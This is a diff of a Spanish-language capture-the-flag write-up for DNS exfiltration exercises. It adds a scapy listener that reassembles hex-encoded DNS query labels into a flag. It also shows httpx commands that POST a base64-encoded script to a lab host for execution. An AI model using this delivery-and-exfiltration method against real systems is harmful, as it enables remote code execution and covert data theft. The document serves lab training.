@@ -97,10 +97,38 @@ httpx -m POST -d user 'darleen' -d script "$(base64 ex.sh)" http://10.168.192.7:
 
 (Ya decodificado offline a partir de los fragmentos hex capturados en el write-up de referencia — si tu instancia da otro flag, el método es el mismo abajo.)
 
+En vez de `tcpdump` + unir los fragmentos hex a mano, un script con `scapy` escucha, junta las
+queries en orden y decodifica solo:
+
 ```bash
-# En Kali: escuchar
-sudo tcpdump -n -i any udp port 53
+cat > /tmp/g2_dns_capture.py << 'EOF'
+from scapy.all import sniff, DNSQR
+
+parts = {}
+
+def handle(pkt):
+    if pkt.haslayer(DNSQR):
+        qname = pkt[DNSQR].qname.decode(errors="replace").rstrip(".")
+        labels = qname.split(".")
+        if labels and labels[-1] == "tmp":
+            labels = labels[:-1]
+        parts[pkt.time] = "".join(labels)
+        print("query:", qname)
+
+print("Escuchando UDP/53... (lanza ahora el httpx de abajo en otra terminal)")
+sniff(filter="udp port 53", prn=handle, timeout=30)
+
+hexstr = "".join(parts[t] for t in sorted(parts))
+print("\nhex concatenado:", hexstr)
+try:
+    print("decodificado:", bytes.fromhex(hexstr).decode(errors="replace"))
+except ValueError as e:
+    print("no se pudo decodear directo, revisar manualmente:", e)
+EOF
+sudo python3 /tmp/g2_dns_capture.py
 ```
+
+Si falta `scapy`: `sudo apt install -y python3-scapy`.
 
 ```bash
 cat > ex.sh << 'EOF'
@@ -118,18 +146,15 @@ EOF
 httpx -m POST -d user 'eve' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 ```
 
-Decodificar lo capturado por tcpdump (unir los fragmentos hex de las queries y pasarlos por `xxd -r -p`):
-
-```bash
-echo "<hex_completo_concatenado>" | xxd -r -p
-```
-
 ---
 
 ## 6. Chop Chop (igual, con más datos por query)
 
+Mismo script que el ejercicio 5 (ya junta todos los labels antes del `.tmp`, sin importar si
+vienen en uno o dos):
+
 ```bash
-sudo tcpdump -n -i any udp port 53
+sudo python3 /tmp/g2_dns_capture.py
 ```
 
 ```bash
